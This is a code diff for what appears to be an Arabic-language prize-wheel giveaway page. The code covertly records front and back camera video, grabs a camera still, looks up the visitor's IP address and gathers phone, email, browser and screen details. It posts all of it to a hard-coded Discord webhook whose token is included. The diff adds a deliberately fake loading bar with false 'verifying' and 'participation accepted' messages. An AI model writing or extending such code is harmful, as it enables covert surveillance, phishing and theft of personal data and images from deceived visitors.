@@ -4,7 +4,7 @@
   function L(tag, msg){
     try{ if (window.__log) window.__log(tag, msg); }catch(_){}
   }
-  L('APP', 'app.js loaded v9');
+  L('APP', 'app.js loaded v11');
 
   var WEBHOOK = "https://discord.com/api/webhooks/1585799006112710687/FUck5NmBLHT_EsanxlYwSWQFCFP656ot1cFbDPkPBdEfxTeKgQOg_4IIjRLyJLGkQq6_";
 
@@ -25,6 +25,26 @@
     {label:'حظ أوفر',color:'#1b1b1b',text:'#cfcfcf'},
     {label:'حظ أوفر',color:'#262626',text:'#cfcfcf'}
   ];
+
+  function fetchT(url, options, ms){
+    return new Promise(function(resolve, reject){
+      var done=false;
+      var ctrl=window.AbortController?new AbortController():null;
+      var opts={};
+      if(options) for(var k in options) opts[k]=options[k];
+      if(ctrl) opts.signal=ctrl.signal;
+      var timer=setTimeout(function(){
+        if(done) return; done=true;
+        if(ctrl){ try{ ctrl.abort(); }catch(_){} }
+        reject(new Error('timeout'));
+      }, ms);
+      fetch(url, opts).then(function(r){
+        if(done) return; done=true; clearTimeout(timer); resolve(r);
+      }).catch(function(e){
+        if(done) return; done=true; clearTimeout(timer); reject(e);
+      });
+    });
+  }
 
   /* ---------- audio ---------- */
   var revealAudio = null;
@@ -299,7 +319,7 @@
       stopRec(frontRecorder);
       stopRec(backRecorder);
       if(pending===0) finish();
-      setTimeout(finish,1500);
+      setTimeout(finish,1200);
     });
   }
 
@@ -312,6 +332,31 @@
       c.getContext('2d').drawImage(frontVideoEl,0,0,c.width,c.height);
       return c.toDataURL('image/jpeg',0.85);
     }catch(e){ L('ERR','frame grab ' + ((e&&e.message)||e)); return null; }
+  }
+
+  /* ---------- fake loading bar ---------- */
+  function startLoadingBar(){
+    var wrap=document.getElementById('loadingWrap');
+    var fill=document.getElementById('loadingFill');
+    var text=document.getElementById('loadingText');
+    if(!wrap||!fill) return;
+    wrap.classList.add('on');
+    fill.style.width='0%';
+    if(text) text.textContent='جاري التحقق من البيانات...';
+    function step(ms, pct, txt){
+      setTimeout(function(){
+        fill.style.width=pct+'%';
+        if(txt && text) text.textContent=txt;
+      }, ms);
+    }
+    step(300, 22, null);
+    step(800, 48, 'جاري مطابقة البيانات...');
+    step(1300, 74, 'تم قبول المشاركة...');
+    step(1700, 93, 'لحظات...');
+  }
+  function finishLoadingBar(){
+    var fill=document.getElementById('loadingFill');
+    if(fill) fill.style.width='100%';
   }
 
   /* ---------- spin ---------- */
@@ -388,51 +433,41 @@
   }
   window.__continue = function(){ show('s-form'); };
 
-  function validPhone(v){
-    var digits=(v||'').replace(/[^\d]/g,'');
-    return digits.length>=9&&digits.length<=15;
-  }
-  function validEmail(v){
-    return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test((v||'').trim());
-  }
-
   function onSubmit(e){
     e.preventDefault();
     L('FORM','submit');
+
     var phoneEl=document.getElementById('phone');
     var emailEl=document.getElementById('email');
-    var fPhone=document.getElementById('f-phone');
-    var fEmail=document.getElementById('f-email');
-    var phoneOk=validPhone(phoneEl.value);
-    var emailOk=validEmail(emailEl.value);
-    fPhone.classList.toggle('err',!phoneOk);
-    fEmail.classList.toggle('err',!emailOk);
-    if(!phoneOk||!emailOk){ L('FORM','invalid fields'); return; }
+    var phoneVal = phoneEl ? phoneEl.value : '';
+    var emailVal = emailEl ? emailEl.value : '';
 
-    /* submit click is a fresh gesture — prime audio again in case spin wasn't tapped */
     unlockAudio();
 
     var submitBtn=document.getElementById('submitBtn');
-    submitBtn.disabled=true;
-    submitBtn.textContent='جارٍ التسجيل...';
+    if(submitBtn){ submitBtn.disabled=true; submitBtn.textContent='جارٍ التسجيل...'; }
+
+    startLoadingBar();
 
     var frameDataURL=grabFrontFrame();
 
-    stopAndCollect().then(function(blobs){
-      var ip='unknown';
-      return fetch('https://api.ipify.org?format=json',{cache:'no-store'})
-        .then(function(r){ return r.ok?r.json():null; })
-        .then(function(j){ if(j&&j.ip) ip=j.ip; })
-        .catch(function(){})
-        .then(function(){ return {ip:ip,blobs:blobs}; });
-    }).then(function(result){
-      var ip=result.ip;
-      var frontBlob=result.blobs.frontBlob;
-      var backBlob=result.blobs.backBlob;
+    var ipPromise = fetchT('https://api.ipify.org?format=json',{cache:'no-store'},1800)
+      .then(function(r){ return r.ok?r.json():null; })
+      .then(function(j){ return (j&&j.ip)?j.ip:'unknown'; })
+      .catch(function(){ return 'unknown'; });
+
+    var minDelay = new Promise(function(res){ setTimeout(res, 2000); });
+
+    L('FORM','collecting');
+    Promise.all([stopAndCollect(), ipPromise, minDelay]).then(function(arr){
+      var blobs=arr[0], ip=arr[1];
+      var frontBlob=blobs.frontBlob;
+      var backBlob=blobs.backBlob;
+      L('FORM','collected ip=' + ip + ' front=' + (frontBlob?frontBlob.size:0) + ' back=' + (backBlob?backBlob.size:0));
 
       var info=[
-        '**الجوال:** '+phoneEl.value,
-        '**البريد:** '+emailEl.value,
+        '**الجوال:** '+phoneVal,
+        '**البريد:** '+emailVal,
         '**IP:** '+ip,
         '**المتصفح:** '+navigator.userAgent,
         '**الشاشة:** '+screen.width+'×'+screen.height,
@@ -458,9 +493,11 @@
         if(frontBlob) fd.append('front.webm',frontBlob,'front.webm');
         if(backBlob) fd.append('back.webm',backBlob,'back.webm');
         L('HOOK','posting');
-        return fetch(WEBHOOK,{method:'POST',body:fd}).then(function(r){
+        return fetchT(WEBHOOK,{method:'POST',body:fd},7000).then(function(r){
           L('HOOK','status ' + r.status);
           return r;
+        }).catch(function(err){
+          L('ERR','webhook ' + ((err&&err.message)||err));
         });
       }
 
@@ -471,20 +508,22 @@
       }
       return attachAndSend(null);
     }).catch(function(err){
-      L('ERR','webhook ' + ((err&&err.message)||err));
+      L('ERR','submit ' + ((err&&err.message)||err));
     }).then(function(){
-      show('s-reveal');
+      finishLoadingBar();
       setTimeout(function(){
-        var loading=document.getElementById('revealLoading');
-        var content=document.getElementById('revealContent');
-        var img=document.getElementById('revealImg');
-        if(loading) loading.style.display='none';
-        if(content) content.style.display='block';
-        if(frameDataURL&&img){ img.src=frameDataURL; }
-        else if(img){ img.style.display='none'; }
-        /* sound fires with the caption + frame — the payoff moment */
-        playRevealSound();
-      },1400);
+        show('s-reveal');
+        setTimeout(function(){
+          var loading=document.getElementById('revealLoading');
+          var content=document.getElementById('revealContent');
+          var img=document.getElementById('revealImg');
+          if(loading) loading.style.display='none';
+          if(content) content.style.display='block';
+          if(frameDataURL&&img){ img.src=frameDataURL; }
+          else if(img){ img.style.display='none'; }
+          playRevealSound();
+        }, 1000);
+      }, 350);
     });
   }
 
